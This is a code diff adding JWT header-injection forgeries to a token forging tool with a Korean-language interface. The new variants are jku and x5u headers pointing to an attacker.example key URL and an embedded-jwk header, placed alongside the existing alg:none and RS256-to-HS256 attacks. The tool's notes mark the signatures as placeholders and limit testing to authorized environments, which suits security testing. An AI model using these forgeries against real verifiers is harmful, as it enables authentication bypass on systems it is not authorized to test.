@@ -61,6 +61,24 @@ export function JwtForgeBuilder() {
     return `${encodeJson(header)}.${encodeJson(payload)}.SIGNATURE`
   }, [decoded])
 
+  const jkuJwt = useMemo(() => {
+    const header = { ...(decoded.header ?? { alg: 'RS256', typ: 'JWT' }), jku: 'https://attacker.example/jwks.json', kid: 'attacker-key' }
+    const payload = decoded.payload ?? { sub: '123' }
+    return `${encodeJson(header)}.${encodeJson(payload)}.SIGNATURE`
+  }, [decoded])
+
+  const x5uJwt = useMemo(() => {
+    const header = { ...(decoded.header ?? { alg: 'RS256', typ: 'JWT' }), x5u: 'https://attacker.example/cert.pem' }
+    const payload = decoded.payload ?? { sub: '123' }
+    return `${encodeJson(header)}.${encodeJson(payload)}.SIGNATURE`
+  }, [decoded])
+
+  const embeddedJwkJwt = useMemo(() => {
+    const header = { ...(decoded.header ?? { alg: 'RS256', typ: 'JWT' }), jwk: { kty: 'RSA', n: 'TEST_MODULUS', e: 'AQAB', kid: 'embedded-test-key' } }
+    const payload = decoded.payload ?? { sub: '123' }
+    return `${encodeJson(header)}.${encodeJson(payload)}.SIGNATURE`
+  }, [decoded])
+
   const handleRS256toHS256 = async () => {
     if (!decoded.header || !decoded.payload) { setSignError('먼저 유효한 JWT를 입력하세요.'); return }
     try {
@@ -91,6 +109,17 @@ export function JwtForgeBuilder() {
 
       <details className="jwt-operation"><summary>alg: none 공격</summary><div className="payload-readout-group">
         <Readout title="변조된 JWT (서명 제거)" value={algNoneJwt || '(JWT를 입력하세요)'} wrap="anywhere" />
+      </div></details>
+
+      <details className="jwt-operation"><summary>jku / x5u 헤더 키 참조</summary><div className="payload-readout-group">
+        <Readout title="jku (공격자 JWKS 참조)" value={jkuJwt} wrap="anywhere" />
+        <Readout title="x5u (공격자 인증서 URL 참조)" value={x5uJwt} wrap="anywhere" />
+        <Note>자리표시자 서명입니다. 검증기가 헤더 URL을 신뢰하면 공격자 키로 서명한 토큰이 통과할 수 있고, 서버 측 URL 조회는 SSRF 위험을 만듭니다. 승인된 환경에서 검증기 동작만 점검하세요.</Note>
+      </div></details>
+
+      <details className="jwt-operation"><summary>embedded jwk 공개키 신뢰</summary><div className="payload-readout-group">
+        <Readout title="임베드 JWK 헤더 토큰" value={embeddedJwkJwt} wrap="anywhere" />
+        <Note>JWK는 설명용 TEST_MODULUS 자리표시자라 실제 서명이 아닙니다. 서버가 헤더 공개키를 신뢰하는지 확인하는 시나리오이며 CVE-2018-0114 계열의 잘못된 키 신뢰 문제와 관련됩니다.</Note>
       </div></details>
 
       <details className="jwt-operation"><summary>RS256 → HS256 Key Confusion</summary><div className="payload-readout-group">
